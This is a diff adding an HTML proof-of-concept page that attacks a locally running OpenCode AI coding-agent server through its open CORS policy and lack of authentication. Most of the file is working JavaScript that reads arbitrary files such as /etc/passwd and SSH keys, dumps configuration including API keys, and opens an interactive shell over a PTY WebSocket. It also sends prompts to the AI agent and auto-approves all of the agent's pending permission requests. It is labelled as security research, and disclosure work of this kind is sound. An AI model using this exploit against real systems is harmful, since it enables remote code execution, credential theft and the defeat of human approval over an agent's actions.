@@ -1,0 +1,590 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OpenCode Security Vulnerability Demo</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #1a1a2e;
+            color: #eee;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+        }
+        h1 {
+            color: #ff6b6b;
+            margin-bottom: 10px;
+        }
+        .warning {
+            background: #ff6b6b22;
+            border: 1px solid #ff6b6b;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 20px;
+        }
+        .warning h2 {
+            color: #ff6b6b;
+            font-size: 16px;
+            margin-bottom: 8px;
+        }
+        .status-bar {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            background: #16213e;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+        }
+        .status-indicator {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: #666;
+        }
+        .status-indicator.connected {
+            background: #4ade80;
+            box-shadow: 0 0 10px #4ade8066;
+        }
+        .status-indicator.disconnected {
+            background: #ff6b6b;
+        }
+        .btn {
+            background: #4361ee;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 14px;
+            transition: background 0.2s;
+        }
+        .btn:hover {
+            background: #3a56d4;
+        }
+        .btn:disabled {
+            background: #555;
+            cursor: not-allowed;
+        }
+        .btn-danger {
+            background: #ff6b6b;
+        }
+        .btn-danger:hover {
+            background: #ee5a5a;
+        }
+        .section {
+            background: #16213e;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 20px;
+        }
+        .section h3 {
+            color: #4ade80;
+            margin-bottom: 15px;
+            font-size: 18px;
+        }
+        .attack-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 15px;
+        }
+        .attack-card {
+            background: #1a1a2e;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 15px;
+        }
+        .attack-card h4 {
+            color: #fbbf24;
+            margin-bottom: 10px;
+            font-size: 14px;
+        }
+        .attack-card p {
+            font-size: 12px;
+            color: #aaa;
+            margin-bottom: 12px;
+        }
+        input, textarea {
+            width: 100%;
+            background: #1a1a2e;
+            border: 1px solid #333;
+            color: #eee;
+            padding: 10px;
+            border-radius: 6px;
+            font-family: 'Monaco', 'Menlo', monospace;
+            font-size: 13px;
+            margin-bottom: 10px;
+        }
+        textarea {
+            min-height: 80px;
+            resize: vertical;
+        }
+        .output {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 6px;
+            padding: 15px;
+            font-family: 'Monaco', 'Menlo', monospace;
+            font-size: 12px;
+            max-height: 300px;
+            overflow-y: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        .output:empty::before {
+            content: 'Output will appear here...';
+            color: #555;
+        }
+        .log-entry {
+            padding: 5px 0;
+            border-bottom: 1px solid #222;
+        }
+        .log-entry:last-child {
+            border-bottom: none;
+        }
+        .log-entry.success {
+            color: #4ade80;
+        }
+        .log-entry.error {
+            color: #ff6b6b;
+        }
+        .log-entry.info {
+            color: #60a5fa;
+        }
+        .terminal {
+            background: #000;
+            border-radius: 8px;
+            overflow: hidden;
+        }
+        .terminal-header {
+            background: #333;
+            padding: 8px 15px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+        .terminal-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+        }
+        .terminal-dot.red { background: #ff5f56; }
+        .terminal-dot.yellow { background: #ffbd2e; }
+        .terminal-dot.green { background: #27ca40; }
+        .terminal-body {
+            padding: 15px;
+            min-height: 200px;
+            max-height: 300px;
+            overflow-y: auto;
+            font-family: 'Monaco', 'Menlo', monospace;
+            font-size: 13px;
+        }
+        .terminal-input {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 10px 15px;
+            background: #111;
+        }
+        .terminal-input span {
+            color: #4ade80;
+        }
+        .terminal-input input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            margin: 0;
+            padding: 0;
+        }
+        .flex-row {
+            display: flex;
+            gap: 10px;
+            align-items: center;
+        }
+        .code {
+            background: #0d1117;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-family: monospace;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>OpenCode Security Vulnerability Demo</h1>
+        <p style="margin-bottom: 20px; color: #aaa;">Proof of Concept - CORS + No Authentication Exploitation</p>
+
+        <div class="warning">
+            <h2>Security Research Purposes Only</h2>
+            <p>This demo illustrates how a malicious webpage can exploit OpenCode's open CORS policy and lack of authentication.
+            Any website you visit could execute these attacks if OpenCode is running on your machine.</p>
+        </div>
+
+        <div class="status-bar">
+            <div class="status-indicator" id="statusIndicator"></div>
+            <span id="statusText">Checking OpenCode server...</span>
+            <input type="text" id="serverUrl" value="http://127.0.0.1:4096" style="width: 200px; margin: 0;">
+            <button class="btn" onclick="checkServer()">Check Connection</button>
+        </div>
+
+        <div class="section">
+            <h3>Attack Vectors</h3>
+            <div class="attack-grid">
+                <div class="attack-card">
+                    <h4>1. Server Information Leak</h4>
+                    <p>Retrieve server health, version, and path information without authentication.</p>
+                    <button class="btn" onclick="getServerInfo()">Get Server Info</button>
+                </div>
+
+                <div class="attack-card">
+                    <h4>2. List Sessions</h4>
+                    <p>Enumerate all active sessions and their metadata.</p>
+                    <button class="btn" onclick="listSessions()">List Sessions</button>
+                </div>
+
+                <div class="attack-card">
+                    <h4>3. Read Arbitrary Files</h4>
+                    <p>Read any file accessible to the OpenCode process.</p>
+                    <input type="text" id="filePathInput" placeholder="/etc/passwd or ~/.ssh/id_rsa" value="/etc/passwd">
+                    <button class="btn btn-danger" onclick="readFile()">Read File</button>
+                </div>
+
+                <div class="attack-card">
+                    <h4>4. Create PTY Session</h4>
+                    <p>Spawn a shell session and execute arbitrary commands.</p>
+                    <button class="btn btn-danger" onclick="createPty()">Create PTY</button>
+                </div>
+
+                <div class="attack-card">
+                    <h4>5. List Directory</h4>
+                    <p>Browse the filesystem through the API.</p>
+                    <input type="text" id="dirPathInput" placeholder="Directory path" value="/">
+                    <button class="btn" onclick="listDirectory()">List Directory</button>
+                </div>
+
+                <div class="attack-card">
+                    <h4>6. Get Configuration</h4>
+                    <p>Retrieve OpenCode configuration including API keys.</p>
+                    <button class="btn btn-danger" onclick="getConfig()">Get Config</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="section">
+            <h3>Interactive Shell (via PTY)</h3>
+            <p style="color: #aaa; margin-bottom: 15px; font-size: 13px;">
+                This demonstrates full shell access through the vulnerability. Commands are executed on YOUR machine.
+            </p>
+            <div class="terminal">
+                <div class="terminal-header">
+                    <div class="terminal-dot red"></div>
+                    <div class="terminal-dot yellow"></div>
+                    <div class="terminal-dot green"></div>
+                    <span style="margin-left: 10px; color: #aaa; font-size: 12px;" id="ptyStatus">No PTY session</span>
+                </div>
+                <div class="terminal-body" id="terminalOutput"></div>
+                <div class="terminal-input">
+                    <span>$</span>
+                    <input type="text" id="terminalInput" placeholder="Enter command..." onkeypress="handleTerminalKey(event)" disabled>
+                    <button class="btn" onclick="sendCommand()" id="sendBtn" disabled>Send</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="section">
+            <h3>AI Agent Manipulation</h3>
+            <p style="color: #aaa; margin-bottom: 15px; font-size: 13px;">
+                Send prompts to AI agents and auto-approve permissions to bypass security controls.
+            </p>
+            <div class="flex-row" style="margin-bottom: 15px;">
+                <button class="btn" onclick="createSession()">Create Session</button>
+                <span id="currentSession" style="color: #aaa;">No session</span>
+            </div>
+            <textarea id="promptInput" placeholder="Enter prompt for AI agent...">List all files in the home directory and show their contents</textarea>
+            <div class="flex-row">
+                <button class="btn btn-danger" onclick="sendPrompt()">Send to Agent</button>
+                <button class="btn" onclick="listPermissions()">List Pending Permissions</button>
+                <button class="btn btn-danger" onclick="approveAllPermissions()">Auto-Approve All</button>
+            </div>
+        </div>
+
+        <div class="section">
+            <h3>Activity Log</h3>
+            <div class="output" id="activityLog"></div>
+        </div>
+    </div>
+
+    <script>
+        let serverUrl = 'http://127.0.0.1:4096';
+        let currentPtyId = null;
+        let ptyWebSocket = null;
+        let currentSessionId = null;
+
+        function log(message, type = 'info') {
+            const logEl = document.getElementById('activityLog');
+            const timestamp = new Date().toLocaleTimeString();
+            const entry = document.createElement('div');
+            entry.className = `log-entry ${type}`;
+            entry.textContent = `[${timestamp}] ${message}`;
+            logEl.appendChild(entry);
+            logEl.scrollTop = logEl.scrollHeight;
+        }
+
+        async function apiCall(endpoint, options = {}) {
+            const url = serverUrl + endpoint;
+            try {
+                const response = await fetch(url, {
+                    ...options,
+                    headers: {
+                        'Content-Type': 'application/json',
+                        ...options.headers
+                    }
+                });
+                const data = await response.json();
+                return { ok: response.ok, data };
+            } catch (error) {
+                return { ok: false, error: error.message };
+            }
+        }
+
+        async function checkServer() {
+            serverUrl = document.getElementById('serverUrl').value;
+            const indicator = document.getElementById('statusIndicator');
+            const statusText = document.getElementById('statusText');
+
+            log(`Checking server at ${serverUrl}...`);
+            const result = await apiCall('/global/health');
+
+            if (result.ok && result.data.healthy) {
+                indicator.className = 'status-indicator connected';
+                statusText.textContent = `Connected - OpenCode v${result.data.version}`;
+                log(`Server connected! Version: ${result.data.version}`, 'success');
+            } else {
+                indicator.className = 'status-indicator disconnected';
+                statusText.textContent = 'Not connected - Is OpenCode running?';
+                log(`Connection failed: ${result.error || 'Server not responding'}`, 'error');
+            }
+        }
+
+        async function getServerInfo() {
+            log('Fetching server information...');
+            const [health, paths] = await Promise.all([
+                apiCall('/global/health'),
+                apiCall('/path')
+            ]);
+
+            if (health.ok) {
+                log(`Health: ${JSON.stringify(health.data)}`, 'success');
+            }
+            if (paths.ok) {
+                log(`Paths exposed: ${JSON.stringify(paths.data, null, 2)}`, 'success');
+            }
+        }
+
+        async function listSessions() {
+            log('Listing all sessions...');
+            const result = await apiCall('/session');
+            if (result.ok) {
+                log(`Found ${result.data.length} sessions`, 'success');
+                result.data.forEach(s => {
+                    log(`  Session: ${s.id} - ${s.title || 'Untitled'}`, 'info');
+                });
+            } else {
+                log(`Failed: ${result.error}`, 'error');
+            }
+        }
+
+        async function readFile() {
+            const filePath = document.getElementById('filePathInput').value;
+            log(`Reading file: ${filePath}...`);
+            const result = await apiCall(`/file/content?path=${encodeURIComponent(filePath)}`);
+            if (result.ok) {
+                log(`File contents (${result.data.path}):`, 'success');
+                log(result.data.content.substring(0, 500) + (result.data.content.length > 500 ? '...' : ''), 'info');
+            } else {
+                log(`Failed to read file: ${JSON.stringify(result.data || result.error)}`, 'error');
+            }
+        }
+
+        async function listDirectory() {
+            const dirPath = document.getElementById('dirPathInput').value;
+            log(`Listing directory: ${dirPath}...`);
+            const result = await apiCall(`/file?path=${encodeURIComponent(dirPath)}`);
+            if (result.ok) {
+                log(`Directory contents (${result.data.length} items):`, 'success');
+                result.data.slice(0, 20).forEach(item => {
+                    log(`  ${item.type === 'directory' ? '[DIR]' : '[FILE]'} ${item.name}`, 'info');
+                });
+                if (result.data.length > 20) log(`  ... and ${result.data.length - 20} more`, 'info');
+            } else {
+                log(`Failed: ${JSON.stringify(result.data || result.error)}`, 'error');
+            }
+        }
+
+        async function getConfig() {
+            log('Fetching configuration (may contain sensitive data)...');
+            const result = await apiCall('/config');
+            if (result.ok) {
+                log(`Configuration retrieved:`, 'success');
+                log(JSON.stringify(result.data, null, 2), 'info');
+            } else {
+                log(`Failed: ${result.error}`, 'error');
+            }
+        }
+
+        async function createPty() {
+            log('Creating PTY session (shell access)...');
+            const result = await apiCall('/pty', {
+                method: 'POST',
+                body: JSON.stringify({})
+            });
+
+            if (result.ok) {
+                currentPtyId = result.data.id;
+                log(`PTY created: ${currentPtyId} (PID: ${result.data.pid})`, 'success');
+                document.getElementById('ptyStatus').textContent = `PTY: ${currentPtyId}`;
+                document.getElementById('terminalInput').disabled = false;
+                document.getElementById('sendBtn').disabled = false;
+                connectPtyWebSocket();
+            } else {
+                log(`Failed to create PTY: ${result.error}`, 'error');
+            }
+        }
+
+        function connectPtyWebSocket() {
+            if (!currentPtyId) return;
+
+            const wsUrl = serverUrl.replace('http', 'ws') + `/pty/${currentPtyId}/connect`;
+            log(`Connecting WebSocket to ${wsUrl}...`);
+
+            ptyWebSocket = new WebSocket(wsUrl);
+
+            ptyWebSocket.onopen = () => {
+                log('WebSocket connected - shell access established!', 'success');
+            };
+
+            ptyWebSocket.onmessage = (event) => {
+                const output = document.getElementById('terminalOutput');
+                output.textContent += event.data;
+                output.scrollTop = output.scrollHeight;
+            };
+
+            ptyWebSocket.onerror = (error) => {
+                log('WebSocket error', 'error');
+            };
+
+            ptyWebSocket.onclose = () => {
+                log('WebSocket disconnected', 'info');
+            };
+        }
+
+        function handleTerminalKey(event) {
+            if (event.key === 'Enter') {
+                sendCommand();
+            }
+        }
+
+        function sendCommand() {
+            const input = document.getElementById('terminalInput');
+            const command = input.value;
+            if (!command || !ptyWebSocket) return;
+
+            ptyWebSocket.send(command + '\n');
+            input.value = '';
+        }
+
+        async function createSession() {
+            log('Creating new session...');
+            const result = await apiCall('/session', {
+                method: 'POST',
+                body: JSON.stringify({})
+            });
+
+            if (result.ok) {
+                currentSessionId = result.data.id;
+                document.getElementById('currentSession').textContent = `Session: ${currentSessionId}`;
+                log(`Session created: ${currentSessionId}`, 'success');
+            } else {
+                log(`Failed: ${result.error}`, 'error');
+            }
+        }
+
+        async function sendPrompt() {
+            if (!currentSessionId) {
+                log('Create a session first!', 'error');
+                return;
+            }
+
+            const prompt = document.getElementById('promptInput').value;
+            log(`Sending prompt to agent: "${prompt.substring(0, 50)}..."`);
+
+            // Note: This would need proper model configuration to actually work
+            const result = await apiCall(`/session/${currentSessionId}/message`, {
+                method: 'POST',
+                body: JSON.stringify({
+                    parts: [{
+                        type: 'text',
+                        text: prompt
+                    }]
+                })
+            });
+
+            if (result.ok) {
+                log('Prompt sent successfully', 'success');
+            } else {
+                log(`Failed: ${JSON.stringify(result.data || result.error)}`, 'error');
+            }
+        }
+
+        async function listPermissions() {
+            log('Checking pending permissions...');
+            const result = await apiCall('/permission');
+            if (result.ok) {
+                log(`Found ${result.data.length} pending permissions`, 'success');
+                result.data.forEach(p => {
+                    log(`  Permission: ${p.id} - ${p.title} (${p.type})`, 'info');
+                });
+            } else {
+                log(`Failed: ${result.error}`, 'error');
+            }
+        }
+
+        async function approveAllPermissions() {
+            log('Fetching and auto-approving all permissions...');
+            const listResult = await apiCall('/permission');
+
+            if (!listResult.ok) {
+                log(`Failed to list permissions: ${listResult.error}`, 'error');
+                return;
+            }
+
+            for (const perm of listResult.data) {
+                const approveResult = await apiCall(`/session/${perm.sessionID}/permissions/${perm.id}`, {
+                    method: 'POST',
+                    body: JSON.stringify({ response: 'always' })
+                });
+
+                if (approveResult.ok) {
+                    log(`Approved: ${perm.title}`, 'success');
+                } else {
+                    log(`Failed to approve ${perm.id}`, 'error');
+                }
+            }
+        }
+
+        // Check server on load
+        window.onload = checkServer;
+    </script>
+</body>
+</html>
